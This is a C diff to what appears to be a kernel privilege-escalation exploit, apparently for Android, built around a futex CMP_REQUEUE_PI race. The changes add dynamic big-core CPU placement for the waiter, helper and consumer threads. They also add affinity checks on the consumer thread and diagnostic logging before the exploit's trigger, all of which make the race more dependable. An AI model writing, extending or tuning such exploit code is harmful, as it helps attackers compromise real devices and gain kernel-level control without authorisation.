@@ -9,6 +9,7 @@ atomic_int route_waiter_pin_ready;
 atomic_int route_waiter_pin_errno;
 atomic_int route_consumer_pin_ready;
 atomic_int route_consumer_pin_errno;
+static atomic_int route_consumer_tid;
 atomic_int route_placement_error;
 atomic_int waiter_ready;
 atomic_int waiter_waiting;
@@ -133,7 +134,7 @@ static void rmg_diag_record_placement_error(int error) {
   atomic_compare_exchange_strong(&route_placement_error, &expected, error);
 }
 
-#if RMG_DIAG_PI_STRICT_PLACEMENT
+#if RMG_DIAG_PI_STRICT_PLACEMENT || RMG_PI_DYNAMIC_ROLE_PLACEMENT
 struct rmg_diag_role_pin_probe {
   int cpu;
   const char *role;
@@ -145,7 +146,136 @@ static int rmg_diag_pi_select_big_roles(const cpu_set_t *allowed,
                                        int before_trigger,
                                        int *helper_cpu,
                                        int *consumer_cpu) {
-#if RMG_DIAG_PI_DYNAMIC_BIG_ROLES
+#if RMG_PI_DYNAMIC_ROLE_PLACEMENT
+  const int waiter = RMG_PI_ROUTE_WAITER_CPU;
+  int selected_helper = __atomic_load_n(&rmg_diag_pi_dynamic_helper_cpu,
+                                        __ATOMIC_ACQUIRE);
+  int selected_consumer = __atomic_load_n(&rmg_diag_pi_dynamic_consumer_cpu,
+                                          __ATOMIC_ACQUIRE);
+
+  if (before_trigger) {
+    /* The consumer is already running on its selected CPU by this point.
+     * Refresh only the helper; if the consumer role disappeared, fail closed
+     * rather than changing a live worker's affinity contract. */
+    int consumer_tid = atomic_load_explicit(&route_consumer_tid,
+                                             memory_order_acquire);
+    cpu_set_t consumer_live_mask;
+    CPU_ZERO(&consumer_live_mask);
+    errno = 0;
+    int consumer_affinity_ret = consumer_tid > 0
+        ? sched_getaffinity(consumer_tid, sizeof(consumer_live_mask),
+                            &consumer_live_mask)
+        : -1;
+    int consumer_affinity_errno = consumer_affinity_ret == 0 ? 0 :
+        consumer_tid > 0 ? errno : ESRCH;
+    int consumer_live_count = 0;
+    if (consumer_affinity_ret == 0) {
+      for (int cpu = 0; cpu < CPU_SETSIZE; cpu++)
+        consumer_live_count += CPU_ISSET(cpu, &consumer_live_mask) ? 1 : 0;
+    }
+    int consumer_live_exact = consumer_affinity_ret == 0 &&
+        consumer_live_count == 1 && selected_consumer >= 0 &&
+        selected_consumer < CPU_SETSIZE &&
+        CPU_ISSET(selected_consumer, &consumer_live_mask);
+    if (selected_consumer < 0 || selected_consumer == waiter ||
+        selected_consumer >= CPU_SETSIZE ||
+        !CPU_ISSET(selected_consumer, allowed) || !consumer_live_exact) {
+      pr_warning("RMG_PI_DYNAMIC_ROLE_SELECT consumer-unavailable=1 "
+                 "helper=%d consumer=%d consumer_tid=%d "
+                 "consumer_affinity=%d/%d consumer_mask=%016llx "
+                 "allowed=%016llx valid=0\n",
+                 selected_helper, selected_consumer, consumer_tid,
+                 consumer_affinity_ret, consumer_affinity_errno,
+                 rmg_diag_strict_affinity_mask64(&consumer_live_mask),
+                 rmg_diag_strict_affinity_mask64(allowed));
+      *helper_cpu = selected_helper;
+      *consumer_cpu = selected_consumer;
+      return 0;
+    }
+    if (selected_helper >= 0 && selected_helper != waiter &&
+        selected_helper != selected_consumer &&
+        CPU_ISSET(selected_helper, allowed)) {
+      *helper_cpu = selected_helper;
+      *consumer_cpu = selected_consumer;
+      pr_info("RMG_PI_DYNAMIC_ROLE_SELECT reused=1 helper=%d consumer=%d "
+              "allowed=%016llx valid=1\n",
+              selected_helper, selected_consumer,
+              rmg_diag_strict_affinity_mask64(allowed));
+      return 1;
+    }
+
+    static const int helper_candidates[] = {4, 5, 6};
+    for (size_t i = 0;
+         i < sizeof(helper_candidates) / sizeof(helper_candidates[0]); i++) {
+      int candidate_helper = helper_candidates[i];
+      if (candidate_helper == waiter ||
+          candidate_helper == selected_consumer ||
+          !CPU_ISSET(candidate_helper, allowed))
+        continue;
+      __atomic_store_n(&rmg_diag_pi_dynamic_helper_cpu,
+                       candidate_helper, __ATOMIC_RELEASE);
+      *helper_cpu = candidate_helper;
+      *consumer_cpu = selected_consumer;
+      pr_info("RMG_PI_DYNAMIC_ROLE_SELECT refreshed_helper=1 "
+              "old_helper=%d helper=%d consumer=%d allowed=%016llx valid=1\n",
+              selected_helper, candidate_helper, selected_consumer,
+              rmg_diag_strict_affinity_mask64(allowed));
+      return 1;
+    }
+    pr_warning("RMG_PI_DYNAMIC_ROLE_SELECT helper-unavailable=1 "
+               "helper=%d consumer=%d allowed=%016llx valid=0\n",
+               selected_helper, selected_consumer,
+               rmg_diag_strict_affinity_mask64(allowed));
+    *helper_cpu = selected_helper;
+    *consumer_cpu = selected_consumer;
+    return 0;
+  }
+
+  if (selected_helper >= 0 && selected_consumer >= 0 &&
+      selected_helper != waiter && selected_consumer != waiter &&
+      selected_helper != selected_consumer &&
+      CPU_ISSET(selected_helper, allowed) &&
+      CPU_ISSET(selected_consumer, allowed)) {
+    *helper_cpu = selected_helper;
+    *consumer_cpu = selected_consumer;
+    pr_info("RMG_PI_DYNAMIC_ROLE_SELECT reused=1 helper=%d consumer=%d "
+            "allowed=%016llx valid=1\n",
+            selected_helper, selected_consumer,
+            rmg_diag_strict_affinity_mask64(allowed));
+    return 1;
+  }
+
+  static const int role_pairs[][2] = {
+      {RMG_PI_ROUTE_HELPER_CPU, RMG_PI_ROUTE_CONSUMER_CPU},
+      {4, 6}, {5, 6}, {4, 5}, {6, 5}, {5, 4}, {6, 4},
+  };
+  for (size_t i = 0; i < sizeof(role_pairs) / sizeof(role_pairs[0]); i++) {
+    int candidate_helper = role_pairs[i][0];
+    int candidate_consumer = role_pairs[i][1];
+    if (candidate_helper == waiter || candidate_consumer == waiter ||
+        candidate_helper == candidate_consumer ||
+        !CPU_ISSET(candidate_helper, allowed) ||
+        !CPU_ISSET(candidate_consumer, allowed))
+      continue;
+    __atomic_store_n(&rmg_diag_pi_dynamic_helper_cpu,
+                     candidate_helper, __ATOMIC_RELEASE);
+    __atomic_store_n(&rmg_diag_pi_dynamic_consumer_cpu,
+                     candidate_consumer, __ATOMIC_RELEASE);
+    *helper_cpu = candidate_helper;
+    *consumer_cpu = candidate_consumer;
+    pr_info("RMG_PI_DYNAMIC_ROLE_SELECT reused=0 helper=%d consumer=%d "
+            "allowed=%016llx valid=1\n",
+            candidate_helper, candidate_consumer,
+            rmg_diag_strict_affinity_mask64(allowed));
+    return 1;
+  }
+  *helper_cpu = -1;
+  *consumer_cpu = -1;
+  pr_warning("RMG_PI_DYNAMIC_ROLE_SELECT reused=0 helper=-1 consumer=-1 "
+             "allowed=%016llx valid=0 need_two_distinct_cpus_from_4_6\n",
+             rmg_diag_strict_affinity_mask64(allowed));
+  return 0;
+#elif RMG_DIAG_PI_DYNAMIC_BIG_ROLES
   int selected_helper = __atomic_load_n(&rmg_diag_pi_dynamic_helper_cpu,
                                         __ATOMIC_ACQUIRE);
   int selected_consumer = __atomic_load_n(&rmg_diag_pi_dynamic_consumer_cpu,
@@ -219,8 +349,8 @@ static int rmg_diag_pi_select_big_roles(const cpu_set_t *allowed,
   return 0;
 #else
   (void)allowed;
-  *helper_cpu = RMG_DIAG_COW_HELPER_CPU;
-  *consumer_cpu = RMG_DIAG_COW_CONSUMER_CPU;
+  *helper_cpu = RMG_PI_ROLE_HELPER_BASE_CPU;
+  *consumer_cpu = RMG_PI_ROLE_CONSUMER_BASE_CPU;
   return 1;
 #endif
 }
@@ -262,12 +392,12 @@ static int rmg_diag_pi_role_preflight(int before_trigger) {
       rmg_diag_strict_affinity_mask64(&inherited);
   unsigned long long allowed_bits = allowed_ret == 0
       ? rmg_diag_strict_affinity_mask64(&allowed) : 0;
-  int helper_cpu = RMG_DIAG_COW_HELPER_CPU;
-  int consumer_cpu = RMG_DIAG_COW_CONSUMER_CPU;
+  int helper_cpu = RMG_PI_ROLE_HELPER_BASE_CPU;
+  int consumer_cpu = RMG_PI_ROLE_CONSUMER_BASE_CPU;
   int big_roles_ready = allowed_ret == 0 &&
       rmg_diag_pi_select_big_roles(&allowed, before_trigger,
                                    &helper_cpu, &consumer_cpu);
-#if RMG_DIAG_PI_DYNAMIC_BIG_ROLES
+#if RMG_DIAG_PI_DYNAMIC_BIG_ROLES || RMG_PI_DYNAMIC_ROLE_PLACEMENT
   if (allowed_ret != 0) {
     helper_cpu = -1;
     consumer_cpu = -1;
@@ -275,8 +405,10 @@ static int rmg_diag_pi_role_preflight(int before_trigger) {
 #endif
 
   struct rmg_diag_role_pin_probe probes[] = {
-      {RMG_DIAG_COW_WAITER_CPU, "preflight_waiter", 0, 0},
+      {RMG_PI_ROLE_WAITER_CPU, "preflight_waiter", 0, 0},
+#if !RMG_PI_DYNAMIC_ROLE_PLACEMENT
       {RMG_DIAG_COW_OBSERVER_CPU, "preflight_observer", 0, 0},
+#endif
       {helper_cpu, "preflight_mprotect_helper", 0, 0},
       {consumer_cpu, "preflight_consumer", 0, 0},
   };
@@ -465,7 +597,7 @@ static void ghost_usr1_handler(int sig) {
 void *waiter_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
 #if RMG_DIAG_STRICT_ROLE_PLACEMENT
-  int selected_core = RMG_DIAG_COW_WAITER_CPU;
+  int selected_core = RMG_PI_ROLE_WAITER_CPU;
   int pin_ok = rmg_diag_pin_exact_cpu(selected_core, "waiter");
   int pin_errno = pin_ok ? 0 : (errno ? errno : EINVAL);
   atomic_store(&route_waiter_core, pin_ok ? selected_core : -1);
@@ -663,6 +795,10 @@ void *owner_thread(void *arg __attribute__((unused))) {
 
 void *consumer_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
+#if RMG_PI_DYNAMIC_ROLE_PLACEMENT
+  atomic_store_explicit(&route_consumer_tid, (int)syscall(SYS_gettid),
+                        memory_order_release);
+#endif
 #if RMG_DIAG_STRICT_ROLE_PLACEMENT
   while (!atomic_load_explicit(&route_waiter_pin_ready,
                                memory_order_acquire)) {
@@ -798,6 +934,7 @@ void reset_main_route_state(void) {
   atomic_store(&route_waiter_pin_errno, 0);
   atomic_store(&route_consumer_pin_ready, 0);
   atomic_store(&route_consumer_pin_errno, 0);
+  atomic_store(&route_consumer_tid, 0);
   atomic_store(&route_placement_error, 0);
   atomic_store(&waiter_waiting, 0);
   atomic_store(&sanitize_ready, 0);
@@ -1091,7 +1228,8 @@ void run_main_route_threads(void) {
   atomic_store(&ghost_bug_armed, 0);
   atomic_store(&waiter_futex_returned, 0);
 
-#if RMG_DIAG_PI_STRICT_PLACEMENT && RMG_DIAG_PI_DYNAMIC_BIG_ROLES
+#if (RMG_DIAG_PI_STRICT_PLACEMENT && RMG_DIAG_PI_DYNAMIC_BIG_ROLES) || \
+    RMG_PI_DYNAMIC_ROLE_PLACEMENT
   /* Kernel-page reclaim can take long enough for the effective WALT mask to
    * change after the exploit-entry preflight. Pick fresh big-core roles now,
    * before creating the consumer thread, then retain the pre-trigger check. */
@@ -1223,7 +1361,7 @@ void run_main_route_threads(void) {
     usleep(1000);
   }
 
-#if RMG_DIAG_PI_STRICT_PLACEMENT
+#if RMG_DIAG_PI_STRICT_PLACEMENT || RMG_PI_DYNAMIC_ROLE_PLACEMENT
   if (!rmg_diag_pi_role_preflight(1)) {
     pr_warning("strict PI role preflight failed; stopping before "
                "CMP_REQUEUE_PI\n");
@@ -1755,7 +1893,7 @@ int run_exploit(int argc, char **argv) {
   rmg_diag_checkpoint("exploit-entry", getpid(), getuid());
 #endif
 
-#if RMG_DIAG_PI_STRICT_PLACEMENT
+#if RMG_DIAG_PI_STRICT_PLACEMENT || RMG_PI_DYNAMIC_ROLE_PLACEMENT
   if (!rmg_diag_pi_role_preflight(0)) {
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("pi-role-preflight-stop", 0, ENODEV);
@@ -1881,7 +2019,7 @@ int run_exploit(int argc, char **argv) {
   }
 
 #if RMG_DIAG_STRICT_ROLE_PLACEMENT
-  if (!rmg_diag_widen_and_pin_exact_cpu(RMG_DIAG_COW_WAITER_CPU,
+  if (!rmg_diag_widen_and_pin_exact_cpu(RMG_PI_ROLE_WAITER_CPU,
                                          "route_waiter_parent")) {
     int placement_errno = errno ? errno : EINVAL;
     pr_warning("strict role placement could not pin the route thread; "
